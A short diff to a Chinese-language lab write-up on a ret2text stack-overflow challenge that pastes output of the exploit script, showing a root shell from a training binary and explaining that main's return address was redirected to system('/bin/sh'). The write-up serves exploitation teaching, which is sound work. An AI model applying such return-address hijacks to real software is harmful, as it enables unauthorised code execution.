@@ -292,7 +292,10 @@ $ PROVE=1 python3 exploits/ret2text.py    # 自动执行 id 并校验
 运行结果：
 
 ```
-（把 PROVE=1 那次运行的输出贴在这里）
+[+] Starting local process './challenges/ret2text/ret2text': pid 36
+[+] __PWNED_RET2TEXT__
+uid=0(root) gid=0(root) groups=0(root)
+[+] ret2text 利用成功
 ```
 
 拿到 `uid=0(root)`，说明 `main` 的返回地址确实被改成了 `0x0804863a`，`system("/bin/sh")` 跑起来了。
